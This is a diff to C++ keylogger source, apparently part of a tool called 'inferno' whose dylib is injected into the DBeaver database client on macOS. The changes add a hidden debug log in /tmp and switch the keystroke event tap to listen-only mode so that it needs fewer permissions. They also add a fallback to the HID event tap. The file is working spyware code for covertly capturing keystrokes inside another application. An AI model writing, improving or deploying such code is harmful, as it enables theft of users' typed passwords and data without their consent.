@@ -1,9 +1,12 @@
 #include "../include/KeyLogger.hpp"
 #include <iostream>
 #include <future>
+#include <cstdarg>
 
 #ifdef __APPLE__
 #include <Carbon/Carbon.h>
+#include <unistd.h>
+#include <ApplicationServices/ApplicationServices.h>
 #elif defined(_WIN32)
 // Windows headers included via KeyLogger.hpp
 #elif defined(__linux__)
@@ -23,6 +26,31 @@ namespace inferno {
 
 #ifdef _WIN32
 KeyLogger* KeyLogger::s_instance = nullptr;
+#endif
+
+// ── Debug logging (macOS injection diagnostics) ─────────────────
+// The injected dylib runs inside DBeaver where stdout/stderr are
+// not observable. Mirror the /tmp log pattern used elsewhere.
+#if defined(__APPLE__) && !defined(INFERNO_TESTING)
+static FILE* keylogDebugFile() {
+    static FILE* f = nullptr;
+    if (!f) {
+        f = ::fopen("/tmp/keylogger_debug.log", "a");
+    }
+    return f;
+}
+static void keylogDebug(const char* fmt, ...) {
+    FILE* f = keylogDebugFile();
+    if (!f) return;
+    va_list ap;
+    va_start(ap, fmt);
+    std::vfprintf(f, fmt, ap);
+    va_end(ap);
+    std::fprintf(f, "\n");
+    std::fflush(f);
+}
+#else
+[[maybe_unused]] static void keylogDebug(const char*, ...) {}
 #endif
 
 KeyLogger::KeyLogger() : m_running(false) {
@@ -122,20 +150,44 @@ void KeyLogger::start() {
     m_running = true;
 #else
     CGEventMask eventMask = CGEventMaskBit(kCGEventKeyDown);
-    
+
+    bool ax_trusted = AXIsProcessTrusted();
+    bool listen_ok = CGPreflightListenEventAccess();
+    bool post_ok   = CGPreflightPostEventAccess();
+    keylogDebug("[start] pid=%d ppid=%d getlogin=%s AXIsProcessTrusted=%d Listen=%d Post=%d",
+                static_cast<int>(::getpid()), static_cast<int>(::getppid()),
+                ::getlogin() ? ::getlogin() : "?", ax_trusted ? 1 : 0,
+                listen_ok ? 1 : 0, post_ok ? 1 : 0);
+
     // Note: kCGHIDEventTap requires root or Accessibility permissions.
     // kCGSessionEventTap requires Accessibility permissions.
+    // kCGEventTapOptionListenOnly: passive observer — only needs the
+    // "Input Monitoring" (ListenEvent) TCC grant, not "Post" access.
+    // kCGEventTapOptionDefault would additionally require Post access.
     m_event_tap = CGEventTapCreate(kCGSessionEventTap, kCGHeadInsertEventTap,
-                                   kCGEventTapOptionDefault, eventMask,
+                                   kCGEventTapOptionListenOnly, eventMask,
                                    eventCallback, this);
+
+    keylogDebug("[start] CGEventTapCreate(%s) => %p",
+                "kCGSessionEventTap", static_cast<void*>(m_event_tap));
+    if (!m_event_tap) {
+        // retry once with HID tap for comparison (permission model differs)
+        m_event_tap = CGEventTapCreate(kCGHIDEventTap, kCGHeadInsertEventTap,
+                                       kCGEventTapOptionListenOnly, eventMask,
+                                       eventCallback, this);
+        keylogDebug("[start] CGEventTapCreate(kCGHIDEventTap) => %p",
+                    static_cast<void*>(m_event_tap));
+    }
 
     if (!m_event_tap) {
         std::cerr << "[KeyLogger] Failed to create CGEventTap. Needs Accessibility permissions.\n";
+        keylogDebug("[start] FAILED — no event tap available");
         return;
     }
 
     m_runloop_source = CFMachPortCreateRunLoopSource(kCFAllocatorDefault, m_event_tap, 0);
     m_running = true;
+    keylogDebug("[start] tap OK, spawning runloop thread");
 
     auto shared_promise = std::make_shared<std::promise<void>>();
     auto runloop_future = shared_promise->get_future();
@@ -170,6 +222,7 @@ void KeyLogger::start() {
 
         CFRunLoopAddSource(m_runloop, m_runloop_source, kCFRunLoopCommonModes);
         CGEventTapEnable(m_event_tap, true);
+        keylogDebug("[runloop] entered, tap enabled");
         CFRunLoopRun(); // Blocks until CFRunLoopStop is called
 
         if (observer) {
@@ -180,6 +233,7 @@ void KeyLogger::start() {
 
     // Ensure the runloop is entered and actively running before start() returns
     runloop_future.wait();
+    keylogDebug("[start] runloop thread confirmed running");
 #endif
 }
 
